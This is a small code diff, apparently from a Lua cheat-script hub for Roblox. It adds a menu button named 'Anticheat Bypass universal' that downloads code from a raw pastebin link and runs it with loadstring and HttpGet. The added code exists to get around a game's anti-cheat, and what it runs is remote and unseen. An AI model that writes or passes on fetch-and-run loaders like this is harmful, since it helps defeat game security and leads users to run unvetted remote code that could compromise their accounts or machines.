@@ -785,6 +785,13 @@ Tab7:AddButton({
     end    
 })
 
+Tab7:AddButton({
+    Name = "Anticheat Bypass universal",
+    Callback = function()
+        loadstring(game:HttpGet("https://pastebin.com/raw/5QsWpMUi"))()
+    end    
+})
+
 local Tab8 = Window:MakeTab({
     Name = "Harked/Comet/Quirky Admin",
     Icon = "rbxassetid://196992795",
